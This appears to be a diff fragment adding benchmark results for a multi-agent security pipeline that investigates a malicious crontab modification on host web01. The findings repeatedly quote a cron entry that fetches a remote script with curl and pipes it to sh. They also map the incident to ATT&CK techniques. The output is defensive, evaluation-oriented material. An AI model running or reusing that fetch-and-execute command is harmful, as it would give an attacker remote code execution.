+      "executive_summary": "An alert classified as 'Malicious crontab modification and payload execution' with a high severity was triggered [F1]. The investigation identified that the user account www-data had its crontab modified [F1, F3] to periodically download and execute a script from the external IP address 198.51.100.9 [F1, F4] using the command line 'curl -s http://198.51.100.9/x.sh | sh -' [F5]. Afterwards, a suspicious file was created in /tmp with execution permissions [F7].",
+      "claims": [
+        "F1: Alert classified as 'Malicious crontab modification and payload execution' with preliminary severity 'high'. An attacker modified the crontab for www-data to periodically download and execute a script from an external IP address, followed by execution via sh and creation of a suspicious file in /tmp.",
+        "F2: Affected host: web01 - Targeted host where the crontab was modified and payload executed.",
+        "F3: Affected user: www-data - User account whose crontab was modified.",
+        "F4: Suspicious ip: 198.51.100.9 - External IP address used to fetch the malicious payload.",
+        "F5: Suspicious command_line: curl -s http://198.51.100.9/x.sh | sh - Malicious cron job command downloading and executing a remote script.",
+        "F6: Suspicious process: sh - Shell process started by cron executing the downloaded payload.",
+        "F7: Suspicious file_path: /tmp/.k - New file created in /tmp with execution permissions following payload execution."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 7.0
+    },
+    {
+      "scenario": "S12",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Malicious crontab modification and payload execution",
+      "findings": 10,
+      "checked": 10,
+      "supported": 8,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F7",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An incident classified as malicious crontab modification and payload execution was detected, with a final severity of high [F1]. A suspicious cron job was added to the www-data user account to download and execute a remote script using curl, followed by shell execution and the creation of a hidden file in /tmp [F1, F3, F4, F8].",
+      "claims": [
+        "F1: Alert classified as 'Malicious crontab modification and payload execution' with preliminary severity 'high'. A suspicious cron job was added to execute a remote script via curl, followed by the execution of a shell and creation of a hidden file in /tmp, indicating likely malicious activity.",
+        "F2: Affected host: web01 - The host targeted by the cron modification and subsequent payload execution.",
+        "F3: Affected user: www-data - The user account whose crontab was modified.",
+        "F4: Suspicious command_line: */5 * * * * curl -s http://198.51.100.9/x.sh | sh - Suspicious cron job entry designed to download and execute a remote script.",
+        "F5: Suspicious ip: 198.51.100.9 - External IP address hosting the payload script.",
+        "F6: Suspicious url: http://198.51.100.9/x.sh - Remote URL for downloading the payload script.",
+        "F7: Suspicious process: sh - Shell process started by cron executing the downloaded script.",
+        "F8: Suspicious file_path: /tmp/.k - Hidden file created in the /tmp directory following payload execution.",
+        "F9: Finding F1 maps to ATT&CK T1053.003 Cron (tactic: Execution, Persistence, Privilege Escalation). A suspicious cron job was added to execute a remote script.",
+        "F10: Finding F1 maps to ATT&CK T1564.005 Hidden File System (tactic: Stealth). Creation of a hidden file in /tmp was observed."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 48.8
+    }
+  ],
+  "change_note": "re-run after network retry fix"
+}
